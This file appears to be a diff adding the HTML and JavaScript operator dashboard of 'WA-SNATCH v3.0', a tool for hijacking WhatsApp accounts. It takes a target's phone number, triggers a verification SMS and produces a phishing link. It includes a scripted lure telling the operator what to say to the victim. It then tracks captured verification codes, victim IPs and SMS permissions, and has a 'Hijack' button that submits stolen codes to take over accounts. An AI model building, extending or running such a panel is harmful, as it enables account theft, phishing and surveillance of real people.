@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WA-SNATCH | Command Center</title>
+<style>
+/* ============ ALL CSS EMBEDDED ============ */
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0a0a0f;color:#c0c0c0;font-family:'Courier New',monospace;min-height:100vh}
+.navbar{background:#0d0d1a;padding:14px 24px;display:flex;align-items:center;justify-content:space-between;border-bottom:2px solid #00ff41;position:sticky;top:0;z-index:100}
+.logo{color:#00ff41;font-size:20px;font-weight:bold;text-shadow:0 0 15px rgba(0,255,65,0.6);letter-spacing:2px}
+.status-dot{display:inline-block;width:10px;height:10px;background:#ff0040;border-radius:50%;margin-right:8px;animation:blink 0.8s infinite}
+@keyframes blink{50%{opacity:0}}
+.nav-links{display:flex;gap:16px}
+.nav-link{color:#00cc88;text-decoration:none;padding:6px 14px;border:1px solid #1a3a2a;border-radius:4px;font-size:13px;transition:0.3s}
+.nav-link:hover{background:#0a2a1a;color:#00ff41}
+.container{max-width:1100px;margin:0 auto;padding:24px 16px}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:20px}
+@media(max-width:768px){.grid{grid-template-columns:1fr}}
+.card{background:#0d0d1a;border:1px solid #1a1a2e;border-radius:8px;padding:20px;margin-bottom:20px}
+.card h2{color:#00ff41;font-size:16px;margin-bottom:16px;padding-bottom:8px;border-bottom:1px solid #1a1a2e;display:flex;align-items:center;gap:8px}
+.input-row{display:flex;gap:8px;margin-bottom:12px}
+select,input,button{padding:10px 14px;background:#0a0a14;color:#e0e0e0;border:1px solid #2a2a3a;border-radius:4px;font-family:inherit;font-size:14px}
+select:focus,input:focus{outline:none;border-color:#00ff41}
+button{cursor:pointer;font-weight:bold;transition:0.3s;border:none}
+.btn-attack{background:linear-gradient(135deg,#00aa44,#00ff41);color:#000;padding:12px 28px;font-size:15px}
+.btn-attack:hover{box-shadow:0 0 25px rgba(0,255,65,0.4);transform:translateY(-1px)}
+.btn-attack:disabled{opacity:0.5;cursor:not-allowed}
+.btn-danger{background:#cc0033;color:#fff}
+.btn-danger:hover{background:#ff0040}
+.result-box{display:none;margin-top:16px;padding:16px;background:#0a1a0a;border:1px solid #00ff41;border-radius:6px;word-break:break-all}
+.result-box.error{background:#1a0a0a;border-color:#ff0040;color:#ff6666}
+.url-input{width:100%;padding:8px;background:#050510;color:#00ff41;border:1px solid #00ff41;font-size:12px;margin-top:8px;cursor:pointer}
+.table-wrapper{overflow-x:auto}
+table{width:100%;border-collapse:collapse;font-size:12px}
+th{text-align:left;padding:8px 10px;background:#0a0a14;color:#00ff41;border-bottom:2px solid #1a1a2e;position:sticky;top:0}
+td{padding:6px 10px;border-bottom:1px solid #111}
+tr:hover{background:#0f0f1f}
+.badge{padding:3px 8px;border-radius:10px;font-size:10px;font-weight:bold}
+.badge-code{background:#004400;color:#00ff41}
+.badge-wait{background:#333300;color:#ffaa00}
+.badge-hijack{background:#440000;color:#ff4444}
+.badge-sms{background:#000044;color:#4488ff}
+.live-feed{max-height:350px;overflow-y:auto;font-size:12px;line-height:1.8}
+.feed-entry{padding:4px 0;border-bottom:1px solid #0d0d15}
+.feed-entry.system{color:#5555aa}
+.feed-entry.attack{color:#ffaa00}
+.feed-entry.code{color:#00ff41;font-weight:bold}
+.feed-entry.hijack{color:#ff3333;font-weight:bold;font-size:14px}
+.feed-entry.sms{color:#44aaff}
+.stats-row{display:flex;gap:12px;flex-wrap:wrap}
+.stat-card{flex:1;min-width:120px;background:#0d0d1a;border:1px solid #1a1a2e;border-radius:8px;padding:16px;text-align:center}
+.stat-value{font-size:32px;font-weight:bold;color:#00ff41}
+.stat-label{font-size:11px;color:#666;margin-top:4px;text-transform:uppercase;letter-spacing:1px}
+.toast{position:fixed;top:16px;right:16px;padding:12px 20px;border-radius:6px;color:#fff;font-size:13px;z-index:999;animation:slideIn 0.3s ease;max-width:400px}
+.toast.success{background:#0a3a0a;border:1px solid #00ff41}
+.toast.error{background:#3a0a0a;border:1px solid #ff0040}
+@keyframes slideIn{from{transform:translateX(100%)}to{transform:translateX(0)}}
+</style>
+</head>
+<body>
+
+<nav class="navbar">
+    <span class="logo"><span class="status-dot"></span>WA-SNATCH v3.0</span>
+    <div class="nav-links">
+        <a href="/api/victims" target="_blank" class="nav-link">📊 JSON</a>
+        <a href="/api/stats" target="_blank" class="nav-link">📈 Stats</a>
+        <span class="nav-link" id="telegram_status">🤖 Bot: Checking...</span>
+    </div>
+</nav>
+
+<div class="container">
+    <!-- Stats -->
+    <div class="stats-row" id="stats_row">
+        <div class="stat-card"><div class="stat-value" id="stat_total">0</div><div class="stat-label">Total Attacks</div></div>
+        <div class="stat-card"><div class="stat-value" id="stat_codes">0</div><div class="stat-label">Codes Captured</div></div>
+        <div class="stat-card"><div class="stat-value" id="stat_hijacked">0</div><div class="stat-label">Hijacked</div></div>
+        <div class="stat-card"><div class="stat-value" id="stat_sms">0</div><div class="stat-label">SMS Granted</div></div>
+    </div>
+
+    <div class="grid">
+        <!-- Attack Panel -->
+        <div class="card">
+            <h2>🎯 Launch Attack</h2>
+            <div class="input-row">
+                <select id="country_code">
+                    <option value="1">+1 🇺🇸</option><option value="44">+44 🇬🇧</option>
+                    <option value="91">+91 🇮🇳</option><option value="234">+234 🇳🇬</option>
+                    <option value="55">+55 🇧🇷</option><option value="49">+49 🇩🇪</option>
+                    <option value="7">+7 🇷🇺</option><option value="86">+86 🇨🇳</option>
+                    <option value="81">+81 🇯🇵</option><option value="52">+52 🇲🇽</option>
+                </select>
+                <input type="text" id="victim_number" placeholder="Phone number..." style="flex:1">
+                <button class="btn-attack" id="attack_btn" onclick="launchAttack()">⚡ ATTACK</button>
+            </div>
+            <div class="result-box" id="attack_result"></div>
+        </div>
+
+        <!-- Live Feed -->
+        <div class="card">
+            <h2>📡 Live Feed</h2>
+            <div class="live-feed" id="live_feed">
+                <div class="feed-entry system">⏳ System initialized. Enter a target number above.</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Victims Table -->
+    <div class="card">
+        <h2>💀 Captured Victims <button onclick="refreshVictims()" style="margin-left:auto;padding:6px 12px;font-size:11px;background:#1a1a2e;color:#00ff41;border:1px solid #333;border-radius:4px;cursor:pointer">🔄 Refresh</button></h2>
+        <div class="table-wrapper">
+            <table>
+                <thead>
+                    <tr><th>ID</th><th>Phone</th><th>Code</th><th>Status</th><th>SMS Grant</th><th>SW</th><th>IP</th><th>Date</th><th>Actions</th></tr>
+                </thead>
+                <tbody id="victims_table_body">
+                    <tr><td colspan="9" style="text-align:center;color:#444">Loading...</td></tr>
+                </tbody>
+            </table>
+        </div>
+    </div>
+</div>
+
+<!-- Toast container -->
+<div id="toast_container"></div>
+
+<script>
+// ============ ALL JS EMBEDDED ============
+const BASE = window.location.origin;
+
+// WebSocket for live updates
+let socket = null;
+try {
+    socket = io();
+    socket.on('connect', () => addFeed('🟢 Live connection established', 'system'));
+    socket.on('new_attack', (data) => {
+        addFeed(`🎯 New attack: +${data.cc} ${data.number} | SMS: ${data.sms_status?.message}`, 'attack');
+        refreshStats();
+        refreshVictims();
+    });
+    socket.on('code_captured', (data) => {
+        addFeed(`🔥 CODE: <b style="color:#00ff41;font-size:16px">${data.code}</b> — +${data.number}`, 'code');
+        showToast(`Code captured: ${data.code}`, 'success');
+        refreshStats();
+        refreshVictims();
+    });
+    socket.on('sms_granted', (data) => {
+        addFeed(`🔓 SMS Permission GRANTED: +${data.number} | SW:${data.permissions?.sw_installed}`, 'sms');
+        refreshStats();
+        refreshVictims();
+    });
+    socket.on('broadcast', (data) => {
+        addFeed(`📢 Broadcast: ${data.message}`, 'system');
+    });
+    socket.on('disconnect', () => addFeed('🔴 Connection lost', 'system'));
+} catch(e) {
+    console.log('Socket.IO not available — using polling');
+}
+
+function addFeed(msg, type) {
+    const feed = document.getElementById('live_feed');
+    const entry = document.createElement('div');
+    entry.className = `feed-entry ${type}`;
+    entry.innerHTML = `[${new Date().toLocaleTimeString()}] ${msg}`;
+    feed.prepend(entry);
+    if (feed.children.length > 50) feed.lastChild.remove();
+}
+
+function showToast(msg, type) {
+    const container = document.getElementById('toast_container');
+    const toast = document.createElement('div');
+    toast.className = `toast ${type}`;
+    toast.textContent = msg;
+    container.appendChild(toast);
+    setTimeout(() => toast.remove(), 4000);
+}
+
+async function launchAttack() {
+    const number = document.getElementById('victim_number').value.trim();
+    const cc = document.getElementById('country_code').value;
+    if (!number) return showToast('Enter a phone number first!', 'error');
+    
+    const btn = document.getElementById('attack_btn');
+    btn.disabled = true;
+    btn.textContent = '⏳ Sending SMS...';
+    
+    try {
+        const r = await fetch('/api/trigger_sms', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({cc, number})
+        });
+        const data = await r.json();
+        
+        const resultBox = document.getElementById('attack_result');
+        resultBox.style.display = 'block';
+        
+        if (data.success) {
+            resultBox.className = 'result-box';
+            resultBox.innerHTML = `
+                ✅ <b>SMS Sent!</b> — ${data.sms_result.message}<br><br>
+                <b>📎 Phishing URL:</b><br>
+                <input type="text" class="url-input" value="${data.phishing_url}" readonly onclick="this.select();document.execCommand('copy');showToast('URL copied!','success')"><br>
+                <small style="color:#888">Send this link to your victim. Tell them: <i>"WhatsApp detected unauthorized access. Verify your number immediately."</i></small>
+            `;
+            addFeed(`🎯 Attack launched: +${cc} ${number}`, 'attack');
+        } else {
+            resultBox.className = 'result-box error';
+            resultBox.innerHTML = `❌ <b>Failed:</b> ${data.sms_result?.message || data.error}`;
+        }
+        refreshStats();
+        refreshVictims();
+    } catch(e) {
+        showToast('Error: ' + e.message, 'error');
+    } finally {
+        btn.disabled = false;
+        btn.textContent = '⚡ ATTACK';
+    }
+}
+
+async function refreshVictims() {
+    try {
+        const r = await fetch('/api/victims');
+        const victims = await r.json();
+        const tbody = document.getElementById('victims_table_body');
+        
+        if (victims.length === 0) {
+            tbody.innerHTML = '<tr><td colspan="9" style="text-align:center;color:#444">No victims yet. Launch an attack!</td></tr>';
+            return;
+        }
+        
+        tbody.innerHTML = victims.map(v => {
+            const statusBadge = {
+                'hijacked': '<span class="badge badge-hijack">💀 HIJACKED</span>',
+                'code_captured': '<span class="badge badge-code">🔥 CODE</span>',
+                'sms_sent': '<span class="badge badge-wait">📨 SMS Sent</span>',
+                'pending': '<span class="badge badge-wait">⏳ Pending</span>',
+                'phish_only': '<span class="badge badge-wait">🎣 Phish</span>'
+            }[v.status] || `<span class="badge">${v.status}</span>`;
+            
+            const codeDisplay = v.code ? `<b style="color:#00ff41">${v.code}</b>` : '<span style="color:#555">—</span>';
+            const smsGrant = v.sms_granted ? '✅' : '❌';
+            const swInstall = v.sw_installed ? '✅' : '❌';
+            
+            return `<tr>
+                <td>#${v.id}</td>
+                <td>+${v.cc || ''} ${v.phone || ''}</td>
+                <td>${codeDisplay}</td>
+                <td>${statusBadge}</td>
+                <td>${smsGrant}</td>
+                <td>${swInstall}</td>
+                <td style="font-size:10px;color:#666">${v.ip || '—'}</td>
+                <td style="font-size:10px">${(v.date || '').split(' ')[0]}</td>
+                <td>
+                    ${v.code ? `<button onclick="verifyCode('${v.cc||1}','${v.phone}','${v.code}')" style="padding:4px 8px;font-size:10px;background:#004400;color:#00ff41;border:1px solid #00ff41;border-radius:3px;cursor:pointer">🔓 Hijack</button>` : ''}
+                </td>
+            </tr>`;
+        }).join('');
+    } catch(e) {
+        console.error('Refresh error:', e);
+    }
+}
+
+async function verifyCode(cc, phone, code) {
+    if (!confirm(`Complete hijack for +${cc} ${phone}?`)) return;
+    try {
+        const r = await fetch('/api/verify_code', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({cc, phone, code})
+        });
+        const data = await r.json();
+        if (data.success) {
+            showToast('💀 Account fully hijacked!', 'success');
+            addFeed(`💀 HIJACKED: +${cc} ${phone}`, 'hijack');
+        } else {
+            showToast('Verify failed: ' + JSON.stringify(data.error), 'error');
+        }
+        refreshVictims();
+        refreshStats();
+    } catch(e) {
+        showToast('Error: ' + e.message, 'error');
+    }
+}
+
+async function refreshStats() {
+    try {
+        const r = await fetch('/api/stats');
+        const s = await r.json();
+        document.getElementById('stat_total').textContent = s.total_attacks;
+        document.getElementById('stat_codes').textContent = s.codes_captured;
+        document.getElementById('stat_hijacked').textContent = s.accounts_hijacked;
+        document.getElementById('stat_sms').textContent = s.sms_permissions_granted;
+    } catch(e) {}
+}
+
+// Keyboard shortcut
+document.getElementById('victim_number').addEventListener('keypress', (e) => {
+    if (e.key === 'Enter') launchAttack();
+});
+
+// Initial load
+refreshStats();
+refreshVictims();
+setInterval(refreshStats, 10000);
+setInterval(refreshVictims, 15000);
+
+// Check Telegram
+fetch('/api/stats').then(() => {
+    document.getElementById('telegram_status').textContent = '🤖 Bot: Active';
+    document.getElementById('telegram_status').style.color = '#00ff41';
+}).catch(() => {
+    document.getElementById('telegram_status').textContent = '🤖 Bot: Offline';
+    document.getElementById('telegram_status').style.color = '#ff4444';
+});
+
+console.log('💀 WA-SNATCH Dashboard loaded. Ready for chaos.');
+</script>
+<script src="https://cdn.socket.io/4.5.0/socket.io.min.js"></script>
+</body>
+</html>
